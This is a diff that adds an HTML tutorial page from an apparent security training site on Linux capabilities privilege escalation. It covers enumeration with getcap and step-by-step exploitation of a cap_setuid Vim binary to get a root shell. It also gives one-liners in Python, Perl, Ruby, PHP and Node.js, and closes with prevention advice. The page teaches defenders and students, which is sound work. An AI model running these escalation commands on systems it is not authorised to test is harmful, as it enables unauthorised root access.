@@ -1,0 +1,785 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Capabilities Privilege Escalation - CYBRED Academy</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+
+<style>
+/* Scrollbar width */
+::-webkit-scrollbar {
+    width: 6px;
+    height: 6px;
+}
+
+/* Track */
+::-webkit-scrollbar-track {
+    background: transparent;
+}
+
+/* Thumb */
+::-webkit-scrollbar-thumb {
+    background: #ff2b2b;
+    border-radius: 999px;
+}
+
+/* Hover */
+::-webkit-scrollbar-thumb:hover {
+    background: #ff4040;
+}
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+html{
+    scroll-behavior:smooth;
+}
+
+body{
+    font-family:'Inter',sans-serif;
+    background:#050505;
+    color:#fff;
+    overflow-x:hidden;
+}
+
+.container{
+    width:min(1200px,92%);
+    margin:auto;
+}
+
+section{
+    padding:80px 0;
+}
+
+.section-title{
+    text-align:center;
+    margin-bottom:50px;
+}
+
+.section-title h2{
+    font-size:2.3rem;
+    color:#ff2b2b;
+    margin-bottom:10px;
+}
+
+.section-title p{
+    color:#bbb;
+}
+
+/* Navbar */
+
+.navbar{
+    position:fixed;
+    top:0;
+    left:0;
+    width:100%;
+    z-index:1000;
+    background:rgba(5,5,5,.95);
+    backdrop-filter:blur(10px);
+    border-bottom:1px solid #151515;
+}
+
+.nav-container{
+    width:min(1200px,92%);
+    margin:auto;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    height:75px;
+}
+
+.nav-logo img{
+    height:80px;
+    width:auto;
+    display:block;
+}
+
+.nav-links{
+    display:flex;
+    gap:25px;
+}
+
+.nav-links a{
+    color:#fff;
+    text-decoration:none;
+    transition:.3s;
+    font-weight:600;
+}
+
+.nav-links a:hover{
+    color:#ff2b2b;
+}
+
+.hero{
+    padding-top:100px !important;
+}
+
+@media(max-width:768px){
+
+    .nav-container{
+        flex-direction:column;
+        height:auto;
+        padding:15px 0;
+        gap:10px;
+    }
+
+    .nav-links{
+        gap:15px;
+        flex-wrap:wrap;
+        justify-content:center;
+    }
+
+    .nav-links a{
+        font-size:.95rem;
+    }
+
+}
+
+.hero{
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    text-align:center;
+    background:
+    radial-gradient(circle at center,
+    rgba(255,0,0,.18),
+    transparent 45%),
+    #050505;
+}
+
+.hero-icon{
+    font-size:5rem;
+    margin-bottom:30px;
+    display:block;
+}
+
+.hero h1{
+    font-size:clamp(2.5rem,5vw,4.5rem);
+    margin-bottom:20px;
+}
+
+.hero p{
+    max-width:850px;
+    margin:auto;
+    color:#d0d0d0;
+    font-size:1.1rem;
+    line-height:2;
+}
+
+.cards{
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(320px,1fr));
+    gap:25px;
+}
+
+.card{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:25px;
+    transition:.3s;
+}
+
+.card:hover{
+    transform:translateY(-6px);
+    border-color:#ff2b2b;
+}
+
+.card h3{
+    color:#ff2b2b;
+    margin-bottom:15px;
+    font-size:1.4rem;
+}
+
+.card p{
+    color:#ddd;
+    line-height:1.9;
+    margin-bottom:15px;
+}
+
+.card ul{
+    padding-right:0;
+    padding-left:20px;
+    list-style-type:none;
+}
+
+.card li{
+    margin-bottom:10px;
+    color:#ddd;
+    position:relative;
+    padding-left:20px;
+}
+
+.card li::before{
+    content:"▸";
+    position:absolute;
+    left:0;
+    color:#ff2b2b;
+}
+
+.highlight{
+    background:#0d0d0d;
+}
+
+.code-block{
+    background:#000;
+    border:1px solid #222;
+    border-radius:12px;
+    padding:20px;
+    margin:20px 0;
+    overflow-x:auto;
+}
+
+.code-block pre{
+    font-family:'Courier New',monospace;
+    font-size:0.9rem;
+    color:#00ff00;
+    line-height:1.8;
+}
+
+.code-label{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    padding:4px 12px;
+    border-radius:6px;
+    font-size:0.8rem;
+    font-weight:600;
+    margin-bottom:10px;
+}
+
+.step-number{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    width:35px;
+    height:35px;
+    border-radius:50%;
+    text-align:center;
+    line-height:35px;
+    font-weight:700;
+    margin-left:10px;
+}
+
+.warning-box{
+    background:rgba(255,43,43,0.1);
+    border-left:4px solid #ff2b2b;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.warning-box strong{
+    color:#ff2b2b;
+    display:block;
+    margin-bottom:8px;
+}
+
+.note-box{
+    background:rgba(255,255,255,0.05);
+    border-left:4px solid #666;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.note-box strong{
+    color:#fff;
+    display:block;
+    margin-bottom:8px;
+}
+
+footer{
+    text-align:center;
+    padding:30px;
+    border-top:1px solid #111;
+    color:#777;
+}
+
+@media(max-width:768px){
+
+    section{
+        padding:60px 0;
+    }
+
+    .hero{
+        min-height:auto;
+        padding:70px 0;
+    }
+
+    .hero-icon{
+        font-size:3.5rem;
+    }
+
+    .hero p{
+        font-size:1rem;
+    }
+
+    .section-title h2{
+        font-size:1.8rem;
+    }
+
+}
+
+.toc{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:30px;
+    margin-bottom:40px;
+}
+
+.toc h3{
+    color:#ff2b2b;
+    margin-bottom:20px;
+    font-size:1.5rem;
+}
+
+.toc ul{
+    list-style-type:none;
+}
+
+.toc li{
+    margin-bottom:12px;
+}
+
+.toc a{
+    color:#ddd;
+    text-decoration:none;
+    transition:.3s;
+    display:block;
+    padding:8px 15px;
+    border-radius:8px;
+}
+
+.toc a:hover{
+    background:#1a1a1a;
+    color:#ff2b2b;
+    padding-left:25px;
+}
+
+</style>
+</head>
+
+<body>
+    <nav class="navbar">
+        <div class="nav-container">
+            <a href="#top" class="nav-logo">
+                <img src="CYBRED.png" alt="CYBRED">
+            </a>
+            <div class="nav-links">
+                <a href="#concept">Concept</a>
+                <a href="#enumeration">Enumeration</a>
+                <a href="#exploitation">Exploitation</a>
+                <a href="#summary">Summary</a>
+            </div>
+        </div>
+    </nav>
+
+<!-- HERO -->
+
+<section class="hero" id="top">
+    <div class="container">
+        <span class="hero-icon">⚙️</span>
+        <h1>Capabilities Privilege Escalation</h1>
+        <p>
+            A comprehensive guide to exploiting Linux capabilities for privilege escalation.
+            Learn how attackers leverage misconfigured capabilities to gain root access through
+            granular privilege management bypasses and binary exploitation.
+        </p>
+    </div>
+</section>
+
+<!-- TABLE OF CONTENTS -->
+
+<section>
+    <div class="container">
+        <div class="toc">
+            <h3>📑 Table of Contents</h3>
+            <ul>
+                <li><a href="#concept">1. Understanding Linux Capabilities</a></li>
+                <li><a href="#enumeration">2. Enumeration & Discovery</a></li>
+                <li><a href="#exploitation">3. Step-by-Step Exploitation</a></li>
+                <li><a href="#summary">4. Summary & Best Practices</a></li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 1: CONCEPT -->
+
+<section id="concept">
+    <div class="container">
+        <div class="section-title">
+            <h2>1. Understanding Linux Capabilities</h2>
+            <p>Granular privilege management in Linux</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📚 What are Capabilities?</h3>
+                <p>
+                    Another method system administrators can use to elevate the privilege level of a process or binary
+                    is "capabilities". Capabilities help manage privileges at a more granular level.
+                </p>
+                <p>
+                    For example, if the SOC analyst needs to use a tool that needs to initiate socket connections,
+                    a regular user would not be able to do that. If the system administrator does not want to give
+                    this user higher privileges, they can change the capabilities of the binary.
+                </p>
+                <div class="note-box">
+                    <strong>💡 Key Concept</strong>
+                    As a result, the binary would get through its task without needing a higher-privileged user.
+                    This allows fine-grained control over what specific actions a binary can perform.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔍 Common Capabilities</h3>
+                <ul>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_setuid+ep</code> - Allows changing user ID (including to root)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_setgid+ep</code> - Allows changing group ID</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_net_raw+ep</code> - Allows raw socket access (ping, traceroute)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_net_bind_service+ep</code> - Allows binding to privileged ports (&lt;1024)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_net_admin+ep</code> - Allows network administration tasks</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_ipc_lock+ep</code> - Allows locking memory pages</li>
+                </ul>
+                <div class="warning-box">
+                    <strong>⚠️ Critical Finding</strong>
+                    The <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_setuid+ep</code> capability is particularly dangerous
+                    as it allows a binary to change its user ID to any user (including root) with the capability
+                    immediately active when executed.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 The Vulnerability</h3>
+                <p>
+                    Unlike SUID binaries, capabilities are not visible when using standard file permission checks.
+                    This means privilege escalation vectors through capabilities are not discoverable when enumerating
+                    files looking for SUID.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>ls -l /home/john/vim
+# Output:
+-rwxr-xr-x 1 root root 2906824 Jun 16 02:06 /home/john/vim</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Important</strong>
+                    Notice that Vim does not have the SUID bit set. This privilege escalation vector is therefore
+                    not discoverable when enumerating files looking for SUID. You must specifically check for capabilities.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 2: ENUMERATION -->
+
+<section class="highlight" id="enumeration">
+    <div class="container">
+        <div class="section-title">
+            <h2>2. Enumeration & Discovery</h2>
+            <p>Finding binaries with dangerous capabilities</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔍 Finding Capabilities</h3>
+                <p>
+                    You can use the <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">getcap</code> tool to list
+                    enabled capabilities on the system.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>getcap -r / 2>/dev/null</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Example Output</span>
+<pre>/home/john/vim = cap_setuid+ep
+/usr/lib/x86_64-linux-gnu/gstreamer1.0/gstreamer-1.0/gst-ptp-helper = cap_net_bind_service,cap_net_admin+ep
+/usr/bin/gnome-keyring-daemon = cap_ipc_lock+ep
+/usr/bin/traceroute6.iputils = cap_net_raw+ep
+/usr/bin/ping = cap_net_raw+ep
+/usr/bin/mtr-packet = cap_net_raw+ep</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>⚠️ Error Handling</h3>
+                <p>
+                    When run as an unprivileged user, <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">getcap -r /</code> will
+                    generate a huge amount of errors. It is good practice to redirect the error messages to /dev/null.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Good practice - redirect errors
+getcap -r / 2>/dev/null
+
+# Without error redirection (will produce many errors)
+getcap -r /</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Important</strong>
+                    Always use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">2>/dev/null</code> to suppress permission denied errors
+                    and focus on the actual capability findings.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Identifying Dangerous Capabilities</h3>
+                <p>
+                    Not all capabilities are equally dangerous. Focus on these high-risk capabilities:
+                </p>
+                <ul>
+                    <li><strong>cap_setuid+ep</strong> - Can change UID to root (CRITICAL)</li>
+                    <li><strong>cap_setgid+ep</strong> - Can change GID to root groups</li>
+                    <li><strong>cap_dac_override</strong> - Bypass file read/write/execute permission checks</li>
+                    <li><strong>cap_dac_read_search</strong> - Bypass file read permission checks</li>
+                    <li><strong>cap_fowner</strong> - Bypass permission checks on operations requiring filesystem UID</li>
+                </ul>
+                <div class="note-box">
+                    <strong>💡 GTFOBins Resource</strong>
+                    <a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">GTFOBins</a> has a good list
+                    of binaries that can be leveraged for privilege escalation if you find any set capabilities.
+                    Check the "Capabilities" section for exploitation methods.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📋 Capability Flags Explained</h3>
+                <ul>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">+e</code> - Effective: The capability is active and can be used</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">+p</code> - Permitted: The capability can be made effective</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">+i</code> - Inheritable: The capability can be inherited by child processes</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ep</code> - Both effective and permitted (most common for exploitation)</li>
+                </ul>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Example: cap_setuid+ep
+# +e = capability is effective (active)
+# +p = capability is permitted
+# This means the binary can immediately use setuid() to become root</pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 3: EXPLOITATION -->
+
+<section id="exploitation">
+    <div class="container">
+        <div class="section-title">
+            <h2>3. Step-by-Step Exploitation</h2>
+            <p>Exploiting Vim with cap_setuid capability</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3><span class="step-number">1</span> Identify the Vulnerable Binary</h3>
+                <p>
+                    First, enumerate all capabilities on the system and identify binaries with dangerous capabilities:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>getcap -r / 2>/dev/null</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Output</span>
+<pre>/home/john/vim = cap_setuid+ep
+/usr/bin/ping = cap_net_raw+ep
+/usr/bin/traceroute6.iputils = cap_net_raw+ep</pre>
+                </div>
+                <p>
+                    We found that Vim has <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_setuid+ep</code> capability.
+                    This is our target for privilege escalation!
+                </p>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">2</span> Verify the Binary</h3>
+                <p>
+                    Check the binary to confirm it exists and has the capability set:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>ls -l /home/john/vim
+# Output:
+-rwxr-xr-x 1 root root 2906824 Jun 16 02:06 /home/john/vim
+
+getcap /home/john/vim
+# Output:
+/home/john/vim = cap_setuid+ep</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Verification</strong>
+                    The binary is owned by root, is executable, and has the cap_setuid+ep capability.
+                    This confirms it can be exploited to gain root privileges.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">3</span> Exploit Using Python in Vim</h3>
+                <p>
+                    Vim can execute Python code. We'll use this to import the os module, set the UID to 0 (root),
+                    and spawn a root shell:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>john@capabilities-box:~$ whoami
+john
+
+john@capabilities-box:~$ ./vim -c ':py3 import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Command Breakdown</strong>
+                    <ul style="margin-top:10px;">
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">./vim</code> - Execute the Vim binary with capabilities</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">-c</code> - Execute command after loading Vim</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">:py3</code> - Execute Python 3 code</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">import os</code> - Import the os module</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">os.setuid(0)</code> - Set user ID to 0 (root)</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">os.execl("/bin/sh", "sh", "-c", "reset; exec sh")</code> - Spawn a shell</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">4</span> Verify Root Access</h3>
+                <p>
+                    After executing the exploit, verify that you have root privileges:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>root@capabilities-box:~# id
+uid=0(root) gid=1000(john) groups=1000(john),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),120(lpadmin),131(lxd),132(sambashare)
+
+root@capabilities-box:~# whoami
+root</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>✅ Success!</strong>
+                    You now have a root shell! The uid=0(root) confirms that you have successfully escalated privileges
+                    using the cap_setuid capability on the Vim binary.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Alternative Exploitation Methods</h3>
+                <p>
+                    If Vim doesn't have Python support, or you find other binaries with capabilities,
+                    check GTFOBins for alternative exploitation methods:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># For Python with cap_setuid
+python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+
+# For Perl with cap_setuid
+perl -e 'use POSIX qw(setuid); setuid(0); exec "/bin/bash"'
+
+# For Ruby with cap_setuid
+ruby -e 'Process::Sys.setuid(0); exec "/bin/bash"'
+
+# For PHP with cap_setuid
+php -r "posix_setuid(0); system('/bin/bash');"
+
+# For Node.js with cap_setuid
+node -e 'process.setuid(0); require("child_process").exec("/bin/bash")'</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 GTFOBins</strong>
+                    Visit <a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">https://gtfobins.github.io</a> and
+                    filter by "Capabilities" to find exploitation methods for specific binaries.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SUMMARY -->
+
+<section class="highlight" id="summary">
+    <div class="container">
+        <div class="section-title">
+            <h2>Summary & Best Practices</h2>
+            <p>Key takeaways and prevention strategies</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🎯 Key Takeaways</h3>
+                <ul>
+                    <li>Always check <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">getcap -r / 2>/dev/null</code> during enumeration</li>
+                    <li>Focus on <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_setuid+ep</code> and <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cap_setgid+ep</code> capabilities</li>
+                    <li>Capabilities are NOT visible with standard <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ls -l</code> checks</li>
+                    <li>Use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">getcap</code> to specifically check for capabilities</li>
+                    <li>Check GTFOBins for exploitation methods for specific binaries</li>
+                    <li>Capabilities can be set on copies of binaries in non-standard locations</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🛡️ Prevention Strategies</h3>
+                <ul>
+                    <li>Avoid setting capabilities on user-writable binaries</li>
+                    <li>Regularly audit capabilities using <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">getcap -r /</code></li>
+                    <li>Remove unnecessary capabilities from binaries</li>
+                    <li>Use the principle of least privilege</li>
+                    <li>Monitor for capability changes on critical binaries</li>
+                    <li>Implement file integrity monitoring (FIM)</li>
+                    <li>Use AppArmor or SELinux to restrict binary capabilities</li>
+                </ul>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Remove capabilities from a binary
+setcap -r /path/to/binary
+
+# Set specific capabilities (if needed)
+setcap cap_net_raw+ep /usr/bin/ping
+
+# View capabilities on a specific file
+getcap /path/to/binary</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📚 Essential Commands</h3>
+                <ul>
+                    <li><strong>Find all capabilities:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">getcap -r / 2>/dev/null</code></li>
+                    <li><strong>Check specific file:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">getcap /path/to/binary</code></li>
+                    <li><strong>Remove capabilities:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">setcap -r /path/to/binary</code></li>
+                    <li><strong>Set capabilities:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">setcap cap_setuid+ep /path/to/binary</code></li>
+                    <li><strong>View capabilities man page:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">man capabilities</code></li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🚨 Common Mistakes to Avoid</h3>
+                <ul>
+                    <li>Don't forget to redirect errors: <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">2>/dev/null</code></li>
+                    <li>Don't assume capabilities are only on system binaries - check user directories</li>
+                    <li>Verify the binary is actually executable before attempting exploitation</li>
+                    <li>Check if the binary has the required functionality (e.g., Python support in Vim)</li>
+                    <li>Don't confuse capabilities with SUID - they are different mechanisms</li>
+                    <li>Always verify you have root access after exploitation (<code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">id</code> command)</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<footer>
+    CYBRED Academy © 2026
+</footer>
+
+</body>
+</html>
